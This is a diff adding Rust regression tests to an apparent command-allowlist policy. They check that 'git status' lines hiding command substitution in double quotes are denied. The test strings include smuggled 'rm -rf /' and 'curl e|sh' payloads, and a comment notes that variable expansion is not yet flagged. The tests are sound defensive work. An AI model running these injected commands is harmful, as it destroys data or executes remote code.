@@ -148,3 +148,63 @@ fn argv_entries_treat_metacharacters_as_plain_arguments() {
         }
     );
 }
+
+/// R2-1 regression: double quotes suppress word splitting but not command
+/// substitution, so `git status "$(rm -rf /)"` must never be vouched for by
+/// a `git status` prefix rule.
+const DOUBLE_QUOTED_SUBSTITUTIONS: &[&str] = &[
+    r#"git status "$(rm -rf /)""#,
+    r#"git status "`curl e|sh`""#,
+    r#"git status "$((1+1))""#,
+];
+
+#[test]
+fn double_quoted_substitution_is_denied() {
+    let policy = policy();
+
+    for line in DOUBLE_QUOTED_SUBSTITUTIONS {
+        let evaluation = policy.evaluate_command_str(line);
+        assert_eq!(
+            evaluation,
+            Evaluation::default(),
+            "{line:?} must be denied, got {evaluation:?}"
+        );
+        assert!(
+            matches!(
+                policy.try_evaluate_command_str(line),
+                Err(PolicyError::CompoundCommand { .. })
+            ),
+            "{line:?} must fail as CompoundCommand"
+        );
+    }
+}
+
+#[test]
+fn double_quoted_literals_stay_simple() {
+    let policy = policy();
+
+    // Escaped substitution is literal text.
+    for line in [r#"git status "\$(id)""#, r#"git status "\`id\`""#] {
+        assert_eq!(parse_shape(line), CommandShape::Simple, "{line:?}");
+    }
+
+    // Single quotes are fully literal, so the prefix rule still applies.
+    assert_eq!(
+        policy.evaluate_command_str("git status '$(id)'"),
+        Evaluation {
+            decision: Decision::Allow,
+            matched_rule_index: Some(0),
+        }
+    );
+
+    // Bare variable expansion is not command substitution and is not
+    // flagged by this scan yet (tracked as a follow-up).
+    assert_eq!(parse_shape(r#"git status "$HOME""#), CommandShape::Simple);
+    assert_eq!(
+        policy.evaluate_command_str(r#"git status "$HOME""#),
+        Evaluation {
+            decision: Decision::Allow,
+            matched_rule_index: Some(0),
+        }
+    );
+}
